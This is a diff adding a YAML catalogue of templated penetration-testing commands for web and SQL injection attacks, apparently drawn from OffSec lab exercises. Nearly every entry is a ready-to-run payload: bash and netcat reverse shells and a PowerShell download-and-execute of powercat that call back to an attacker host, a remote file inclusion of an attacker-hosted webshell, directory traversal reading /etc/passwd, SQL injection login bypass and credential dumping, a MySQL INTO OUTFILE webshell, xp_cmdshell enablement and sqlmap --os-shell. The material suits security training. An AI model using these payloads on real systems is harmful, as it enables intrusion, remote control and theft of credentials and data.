@@ -1,0 +1,452 @@
+# -----------------------------------------------------------------------
+# WEB - fingerprinting & enumeration
+# -----------------------------------------------------------------------
+- id: nmap-web-version
+  category: web
+  title: Nmap web server version
+  description: Identify the web server banner/version on an HTTP port.
+  roles: [target]
+  inputs: { port: "80" }
+  command: sudo nmap -p{{port}} -sV {{target}}
+
+- id: nmap-http-enum
+  category: web
+  title: Nmap http-enum
+  description: Fingerprint common web paths/apps with the http-enum NSE script.
+  roles: [target]
+  inputs: { port: "80" }
+  command: sudo nmap -p{{port}} --script=http-enum {{target}}
+
+- id: nmap-web-full
+  category: web
+  title: Nmap full web service scan
+  description: Full-port service+default-script scan to find web apps and their ports.
+  roles: [target]
+  inputs: {}
+  command: sudo nmap -sV -sC -p- {{target}}
+
+- id: add-etc-hosts
+  category: web
+  title: Add /etc/hosts entry
+  description: Map a vhost name to the target IP so the browser/tools can follow app links.
+  roles: [target]
+  inputs: { hostname: "offsecwp" }
+  command: echo "{{target}} {{hostname}}" | sudo tee -a /etc/hosts
+
+- id: gobuster-dir
+  category: web
+  title: Gobuster directory brute-force
+  description: Brute-force files and directories on a web server with a wordlist.
+  roles: [target]
+  inputs: { wordlist: "/usr/share/wordlists/dirb/common.txt", threads: "10" }
+  command: gobuster dir -u {{target}} -w {{wordlist}} -t {{threads}}
+
+- id: gobuster-dir-exclude
+  category: web
+  title: Gobuster dir (exclude status)
+  description: Directory brute-force while blacklisting a noisy status code (e.g. 301 redirects).
+  roles: [target]
+  inputs: { wordlist: "/usr/share/wordlists/dirb/common.txt", status: "301" }
+  command: gobuster dir -u {{target}} -w {{wordlist}} -b {{status}}
+
+- id: gobuster-api-pattern
+  category: web
+  title: Gobuster API endpoint brute-force
+  description: Brute-force API paths with a pattern file (e.g. {GOBUSTER}/v1) and big wordlist.
+  roles: [target]
+  inputs: { port: "5002", wordlist: "/usr/share/wordlists/dirb/big.txt", patternfile: "pattern" }
+  command: gobuster dir -u http://{{target}}:{{port}} -w {{wordlist}} -p {{patternfile}}
+
+- id: curl-headers
+  category: web
+  title: curl response headers
+  description: Dump HTTP response headers to reveal server/tech (-i includes headers).
+  roles: [target]
+  inputs: { port: "80" }
+  command: curl -i http://{{target}}:{{port}}
+
+- id: curl-robots
+  category: web
+  title: curl robots.txt
+  description: Fetch robots.txt to discover disallowed/hidden paths.
+  roles: [target]
+  inputs: {}
+  command: curl http://{{target}}/robots.txt
+
+- id: wpscan-enumerate
+  category: web
+  title: WPScan WordPress enumeration
+  description: Enumerate WordPress plugins, users and themes on a target.
+  roles: [target]
+  inputs: {}
+  command: wpscan --url http://{{target}} --enumerate ap,u,t
+
+# -----------------------------------------------------------------------
+# WEB - API abuse (curl)
+# -----------------------------------------------------------------------
+- id: curl-api-get
+  category: web
+  title: curl API GET
+  description: Query an API endpoint; -i shows the status code (404 vs 405 reveals it exists).
+  roles: [target]
+  inputs: { port: "5002", path: "users/v1" }
+  command: curl -i http://{{target}}:{{port}}/{{path}}
+
+- id: curl-api-post-json
+  category: web
+  title: curl API POST JSON
+  description: Send a JSON body to an API (e.g. login/register) to probe or abuse logic.
+  roles: [target]
+  inputs: { port: "5002", path: "users/v1/register", json: '{"password":"lab","username":"offsec","email":"pwn@offsec.com","admin":"True"}' }
+  command: |
+    curl -d '{{json}}' -H 'Content-Type: application/json' http://{{target}}:{{port}}/{{path}}
+
+- id: curl-api-put-auth
+  category: web
+  title: curl API PUT with token
+  description: Overwrite a resource via PUT using a captured auth token (e.g. reset admin password).
+  roles: [target]
+  inputs: { port: "5002", path: "users/v1/admin/password", token: "PASTE_JWT", json: '{"password": "pwned"}' }
+  command: |
+    curl -X PUT -H 'Content-Type: application/json' -H 'Authorization: OAuth {{token}}' -d '{{json}}' http://{{target}}:{{port}}/{{path}}
+
+# -----------------------------------------------------------------------
+# WEB - Cross-Site Scripting (XSS)
+# -----------------------------------------------------------------------
+- id: xss-test-characters
+  category: web
+  title: XSS special-character probe
+  description: Characters to inject into inputs to see if any return unfiltered (XSS entry point).
+  roles: []
+  inputs: {}
+  command: '< > '' " { } ;'
+
+- id: xss-stored-useragent
+  category: web
+  title: Stored XSS via User-Agent (curl)
+  description: Store an XSS payload through the User-Agent header against a vulnerable logger.
+  roles: [target]
+  inputs: { payload: "<script>alert(42)</script>" }
+  command: curl -i http://{{target}} --user-agent "{{payload}}"
+
+- id: xss-create-admin-useragent
+  category: web
+  title: XSS create-admin payload (curl)
+  description: Deliver a charcode-encoded JS payload (via User-Agent) that an admin's browser runs to add an admin user; proxy through Burp to inspect.
+  roles: [target]
+  inputs: { payload: "<script>eval(String.fromCharCode(/* minified+encoded JS here */))</script>" }
+  command: curl -i http://{{target}} --user-agent "{{payload}}" --proxy 127.0.0.1:8080
+
+# -----------------------------------------------------------------------
+# WEB - Directory Traversal
+# -----------------------------------------------------------------------
+- id: dir-traversal-passwd
+  category: web
+  title: Directory traversal /etc/passwd
+  description: Read /etc/passwd through a vulnerable file parameter using relative paths.
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page" }
+  command: curl "http://{{target}}/{{pageparam}}=../../../../../../../../../etc/passwd"
+
+- id: dir-traversal-encoded
+  category: web
+  title: Traversal via URL-encoded dots (Apache 2.4.49)
+  description: Bypass ../ filters with %2e encoding; --path-as-is stops curl collapsing the path.
+  roles: [target]
+  inputs: { file: "etc/passwd" }
+  command: curl --path-as-is 'http://{{target}}/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/{{file}}'
+
+- id: dir-traversal-grafana
+  category: web
+  title: Grafana traversal (CVE-2021-43798)
+  description: Read arbitrary files through the Grafana plugin path traversal.
+  roles: [target]
+  inputs: { port: "3000", plugin: "alertlist", file: "etc/passwd" }
+  command: curl --path-as-is http://{{target}}:{{port}}/public/plugins/{{plugin}}/../../../../../../../../../../../{{file}}
+
+- id: dir-traversal-windows
+  category: web
+  title: Directory traversal (Windows)
+  description: Read a world-readable Windows file to confirm traversal on a Windows target.
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page" }
+  command: curl "http://{{target}}/{{pageparam}}=../../../../../../../../../Windows/System32/drivers/etc/hosts"
+
+# -----------------------------------------------------------------------
+# WEB - Local / Remote File Inclusion
+# -----------------------------------------------------------------------
+- id: lfi-read-log
+  category: web
+  title: LFI read Apache access log
+  description: Include the access log to review what request data (e.g. User-Agent) you control.
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page", logpath: "var/log/apache2/access.log" }
+  command: curl "http://{{target}}/{{pageparam}}=../../../../../../../../../{{logpath}}"
+
+- id: lfi-log-poison-exec
+  category: web
+  title: LFI log-poisoning command exec
+  description: After poisoning a log with a PHP snippet, include it and run a command via cmd param.
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page", logpath: "var/log/apache2/access.log", cmd: "id" }
+  command: curl "http://{{target}}/{{pageparam}}=../../../../../../../../../{{logpath}}&cmd={{cmd}}"
+
+- id: lfi-php-filter-base64
+  category: web
+  title: LFI php://filter base64 read
+  description: Read PHP source (e.g. config with DB creds) base64-encoded via php://filter.
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page", file: "admin.php" }
+  command: curl "http://{{target}}/{{pageparam}}=php://filter/convert.base64-encode/resource={{file}}"
+
+- id: lfi-data-wrapper
+  category: web
+  title: LFI data:// wrapper RCE
+  description: Execute a PHP snippet via the data:// wrapper (needs allow_url_include).
+  roles: [target]
+  inputs: { pageparam: "meteor/index.php?page", cmd: "ls" }
+  command: curl "http://{{target}}/{{pageparam}}=data://text/plain,<?php%20echo%20system('{{cmd}}');?>"
+
+- id: rfi-remote-webshell
+  category: web
+  title: RFI remote webshell
+  description: Include a webshell hosted on your Kali web server and run commands (needs allow_url_include).
+  roles: [target, attacker]
+  inputs: { pageparam: "meteor/index.php?page", shell: "simple-backdoor.php", cmd: "id" }
+  command: curl "http://{{target}}/{{pageparam}}=http://{{attacker}}/{{shell}}&cmd={{cmd}}"
+
+- id: lfi-bash-reverse-shell
+  category: web
+  title: LFI/CI bash reverse shell payload
+  description: Command to inject (via LFI cmd param or command injection) for a bash reverse shell; start a listener first.
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: bash -c "bash -i >& /dev/tcp/{{attacker}}/{{port}} 0>&1"
+
+# -----------------------------------------------------------------------
+# WEB - File Upload
+# -----------------------------------------------------------------------
+- id: webshell-copy-bypass-ext
+  category: web
+  title: Copy webshell with bypass extension
+  description: Copy a PHP webshell as .pHP to bypass case-sensitive extension blacklists.
+  roles: []
+  inputs: { src: "/usr/share/webshells/php/simple-backdoor.php", dst: "./simple-backdoor.pHP" }
+  command: cp {{src}} {{dst}}
+
+- id: webshell-exec
+  category: web
+  title: Execute uploaded webshell
+  description: Run commands through an uploaded webshell via the cmd parameter.
+  roles: [target]
+  inputs: { path: "meteor/uploads/simple-backdoor.pHP", cmd: "dir" }
+  command: curl --path-as-is "http://{{target}}/{{path}}?cmd={{cmd}}"
+
+- id: ssh-keygen-for-upload
+  category: web
+  title: Generate SSH key for authorized_keys overwrite
+  description: Create a keypair and an authorized_keys file to overwrite via a file-upload traversal.
+  roles: []
+  inputs: { keyfile: "fileup" }
+  command: |
+    ssh-keygen -f {{keyfile}}
+    cat {{keyfile}}.pub > authorized_keys
+
+- id: ssh-with-key
+  category: web
+  title: SSH using recovered/placed key
+  description: Connect via SSH using a stolen or planted private key on a custom port.
+  roles: [target]
+  inputs: { keyfile: "dt_key", user: "offsec", port: "2222" }
+  command: |
+    chmod 400 {{keyfile}}
+    ssh -i {{keyfile}} -p {{port}} {{user}}@{{target}}
+
+# -----------------------------------------------------------------------
+# WEB - Command Injection
+# -----------------------------------------------------------------------
+- id: cmdi-post
+  category: web
+  title: Command injection via POST
+  description: Inject a command into a vulnerable POST parameter (chain with ; or &&).
+  roles: [target]
+  inputs: { port: "8000", endpoint: "archive", param: "Archive", payload: "git version" }
+  command: curl -X POST --data '{{param}}={{payload}}' http://{{target}}:{{port}}/{{endpoint}}
+
+- id: cmdi-detect-shell
+  category: web
+  title: Command injection PowerShell/CMD detector
+  description: Payload that prints CMD or PowerShell to reveal which Windows shell runs your input.
+  roles: []
+  inputs: {}
+  command: (dir 2>&1 *`|echo CMD);&<# rem #>echo PowerShell
+
+- id: cmdi-powercat-revshell
+  category: web
+  title: Command injection Powercat reverse shell
+  description: Download Powercat from your web server and open a reverse shell (Windows target); listener first.
+  roles: [target, attacker]
+  inputs: { port: "4444" }
+  command: IEX (New-Object System.Net.Webclient).DownloadString("http://{{attacker}}/powercat.ps1");powercat -c {{attacker}} -p {{port}} -e powershell
+
+- id: cmdi-linux-revshell
+  category: web
+  title: Command injection Linux reverse shell
+  description: mkfifo/nc reverse shell payload to inject on a Linux target; start a listener first.
+  roles: [target, attacker]
+  inputs: { port: "4444" }
+  command: mkfifo /tmp/f; nc {{attacker}} {{port}} < /tmp/f | /bin/bash > /tmp/f
+
+# -----------------------------------------------------------------------
+# SQLi - connecting to databases
+# -----------------------------------------------------------------------
+- id: mysql-connect
+  category: sqli
+  title: Connect to remote MySQL
+  description: Connect to a remote MySQL/MariaDB instance (add --skip-ssl on TLS errors).
+  roles: [target]
+  inputs: { user: "root", password: "root", port: "3306" }
+  command: mysql -u {{user}} -p'{{password}}' -h {{target}} -P {{port}} --skip-ssl
+
+- id: mssql-connect
+  category: sqli
+  title: Connect to remote MSSQL (impacket)
+  description: Connect to MSSQL with impacket using NTLM (-windows-auth).
+  roles: [target]
+  inputs: { user: "Administrator", password: "Lab123" }
+  command: impacket-mssqlclient {{user}}:{{password}}@{{target}} -windows-auth
+
+# -----------------------------------------------------------------------
+# SQLi - manual payloads (pasted into form/URL fields)
+# -----------------------------------------------------------------------
+- id: sqli-auth-bypass
+  category: sqli
+  title: SQLi auth bypass payload
+  description: Username payload that makes the WHERE clause always true to bypass login.
+  roles: []
+  inputs: {}
+  command: offsec' OR 1=1 -- //
+
+- id: sqli-error-version
+  category: sqli
+  title: Error-based version disclosure
+  description: Error-based payload that leaks the DB version into the app response.
+  roles: []
+  inputs: {}
+  command: "' or 1=1 in (select @@version) -- //"
+
+- id: sqli-error-dump-column
+  category: sqli
+  title: Error-based column dump
+  description: Error-based payload to extract a single column value (e.g. a password) for a user.
+  roles: []
+  inputs: { column: "password", table: "users", where: "username = 'admin'" }
+  command: "' or 1=1 in (SELECT {{column}} FROM {{table}} WHERE {{where}}) -- //"
+
+- id: sqli-union-order-by
+  category: sqli
+  title: UNION column count (ORDER BY)
+  description: Increment N until it errors to find the number of columns in the query.
+  roles: []
+  inputs: { n: "1" }
+  command: "' ORDER BY {{n}}-- //"
+
+- id: sqli-union-probe
+  category: sqli
+  title: UNION column position probe
+  description: Find which columns are reflected by selecting marker strings.
+  roles: []
+  inputs: { markers: "'a1', 'a2', 'a3', 'a4', 'a5'" }
+  command: "%' UNION SELECT {{markers}} -- //"
+
+- id: sqli-union-enum
+  category: sqli
+  title: UNION enumerate db/user/version
+  description: Use a UNION SELECT to read current database, user and version.
+  roles: []
+  inputs: {}
+  command: "' UNION SELECT null, null, database(), user(), @@version -- //"
+
+- id: sqli-union-info-schema
+  category: sqli
+  title: UNION enumerate tables/columns
+  description: Read table and column names of the current database from information_schema.
+  roles: []
+  inputs: {}
+  command: "' union select null, table_name, column_name, table_schema, null from information_schema.columns where table_schema=database() -- //"
+
+- id: sqli-union-dump-users
+  category: sqli
+  title: UNION dump users table
+  description: Dump username/password/description from a discovered users table.
+  roles: []
+  inputs: {}
+  command: "' UNION SELECT null, username, password, description, null FROM users -- //"
+
+- id: sqli-blind-boolean
+  category: sqli
+  title: Boolean-based blind SQLi
+  description: Append an always-true condition to infer presence of a record.
+  roles: [target]
+  inputs: { endpoint: "blindsqli.php", param: "user", value: "offsec" }
+  command: "http://{{target}}/{{endpoint}}?{{param}}={{value}}' AND 1=1 -- //"
+
+- id: sqli-blind-time
+  category: sqli
+  title: Time-based blind SQLi
+  description: Infer a true/false condition from a deliberate SLEEP delay.
+  roles: [target]
+  inputs: { endpoint: "blindsqli.php", param: "user", value: "offsec", seconds: "3" }
+  command: "http://{{target}}/{{endpoint}}?{{param}}={{value}}' AND IF (1=1, sleep({{seconds}}),'false') -- //"
+
+# -----------------------------------------------------------------------
+# SQLi - code execution
+# -----------------------------------------------------------------------
+- id: mssql-xp-cmdshell-enable
+  category: sqli
+  title: MSSQL enable xp_cmdshell
+  description: Enable and run xp_cmdshell to execute OS commands via MSSQL.
+  roles: []
+  inputs: { cmd: "whoami" }
+  command: |
+    EXECUTE sp_configure 'show advanced options', 1;
+    RECONFIGURE;
+    EXECUTE sp_configure 'xp_cmdshell', 1;
+    RECONFIGURE;
+    EXECUTE xp_cmdshell '{{cmd}}';
+
+- id: mysql-into-outfile-webshell
+  category: sqli
+  title: MySQL INTO OUTFILE webshell
+  description: Write a PHP webshell to a writable web folder via UNION SELECT INTO OUTFILE.
+  roles: []
+  inputs: { outfile: "/var/www/html/tmp/webshell.php" }
+  command: |
+    ' UNION SELECT "<?php system($_GET['cmd']);?>", null, null, null, null INTO OUTFILE "{{outfile}}" -- //
+
+# -----------------------------------------------------------------------
+# SQLi - sqlmap automation
+# -----------------------------------------------------------------------
+- id: sqlmap-detect
+  category: sqli
+  title: sqlmap detect injection
+  description: Test a URL parameter for SQL injection automatically.
+  roles: [target]
+  inputs: { endpoint: "blindsqli.php", param: "user" }
+  command: sqlmap -u "http://{{target}}/{{endpoint}}?{{param}}=1" -p {{param}}
+
+- id: sqlmap-dump
+  category: sqli
+  title: sqlmap dump database
+  description: Dump the current database's tables/records once injection is confirmed.
+  roles: [target]
+  inputs: { endpoint: "blindsqli.php", param: "user" }
+  command: sqlmap -u "http://{{target}}/{{endpoint}}?{{param}}=1" -p {{param}} --dump
+
+- id: sqlmap-os-shell
+  category: sqli
+  title: sqlmap --os-shell
+  description: Get an interactive OS shell from a saved request (UNION-based preferred over time-based).
+  roles: []
+  inputs: { reqfile: "post.txt", param: "item", webroot: "/var/www/html/tmp" }
+  command: sqlmap -r {{reqfile}} -p {{param}} --os-shell --web-root "{{webroot}}"
